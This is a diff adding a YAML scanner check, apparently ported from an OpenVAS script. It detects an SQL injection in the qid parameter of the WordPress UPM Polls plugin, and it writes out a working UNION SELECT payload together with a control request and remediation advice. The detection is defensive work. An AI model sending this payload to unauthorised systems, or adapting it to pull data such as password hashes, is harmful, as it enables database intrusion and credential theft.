@@ -1,0 +1,102 @@
+# WordPress UPM Polls plugin poll_logs.php qid parameter SQL injection
+#
+# The qid parameter of wp-content/plugins/upm-polls/includes/poll_logs.php is placed in an SQL query without escaping,
+# so a UNION SELECT with six columns shows its values in the page.
+#
+# Detection (benign real-exploitation proof, QoD 75): under the web root, /wordpress and /blog, poll_logs.php must
+# answer 200 for qid=1 (control). The feed then requests
+#   poll_logs.php?qid=-1 UNION ALL SELECT NULL,CONCAT(0x4e4f43544953,A*B),NULL,NULL,NULL,NULL-- 
+# with two random numbers A and B. The page must show NOCTIS followed by A*B, a value computed by the database that
+# appears nowhere in the request, so a page that merely echoes the query cannot match, and the control must not carry
+# the marker. Read-only: no table is touched (there is no FROM clause).
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_upm_polls_plugin_sql_inj_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a computed product instead of the server version (which a page could print on its own)
+# and a control request so an echoing page cannot match.
+uid: dbd01585-cb30-49ff-b864-095d26b1a908
+name: "WordPress UPM Polls plugin poll_logs.php qid parameter SQL injection"
+description: |
+  Tests the WordPress UPM Polls plugin for the SQL injection in the qid parameter of includes/poll_logs.php.
+
+  Under the web root, /wordpress and /blog, the feed requests the plugin script with a normal qid, then with a qid
+  that appends a six-column UNION SELECT whose second column is a string built from two random numbers multiplied by
+  the database. The injection is confirmed when the page shows that string, a value that appears nowhere in the
+  request, and the normal request does not. No table is read or written.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [wordpress, upm-polls, php, sqli, union]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2011/gb_wordpress_upm_polls_plugin_sql_inj_vuln.nasl (GPL-2.0-only)
+  - "https://www.exploit-db.com/search?q=UPM+Polls"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(1000, 9000);
+      let b = rand_int(1000, 9000);
+      #{ a: a, b: b, sum: (a * b).to_string() }
+    store_as: g
+
+  - id: init-ctrl
+    action: set_var
+    var_name: ctrl
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/wordpress", "/blog"]
+      var: adir
+
+  - id: init-probe
+    action: set_var
+    var_name: probe
+    var_value: {status: 0, body: ""}
+
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{adir}}/wp-content/plugins/upm-polls/includes/poll_logs.php?qid=1"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctrl
+
+  - id: probe
+    action: http_request
+    method: GET
+    path: "{{adir}}/wp-content/plugins/upm-polls/includes/poll_logs.php?qid=-1%20UNION%20ALL%20SELECT%20NULL,CONCAT(0x4e4f43544953,{{g.a}}*{{g.b}}),NULL,NULL,NULL,NULL--%20"
+    port: "{{port}}"
+    condition: "ctrl.status == 200"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: probe
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(probe.body) == "string" { probe.body } else { "" };
+      let cb = if type_of(ctrl.body) == "string" { ctrl.body } else { "" };
+      let m = "NOCTIS" + g.sum;
+      #{ ok: ctrl.status == 200 && probe.status == 200 && pb.contains(m) && !cb.contains(m) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "WordPress UPM Polls plugin poll_logs.php qid parameter SQL injection"
+        description: "The qid parameter of the UPM Polls plugin script poll_logs.php was placed in an SQL query without escaping: a UNION SELECT whose second column is a string computed by the database from two random numbers was returned in the page, while a request with a normal qid did not return it. An attacker can read any table of the WordPress database, including user password hashes."
+        remediation: "Remove the UPM Polls plugin, or cast the qid parameter to an integer and use $wpdb->prepare() in poll_logs.php; the plugin is no longer maintained."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{adir}}/wp-content/plugins/upm-polls/includes/poll_logs.php?qid=-1 UNION ALL SELECT NULL,CONCAT(0x4e4f43544953,A*B),... returned NOCTIS{{g.sum}}; a request with qid=1 did not"
+      stop: true
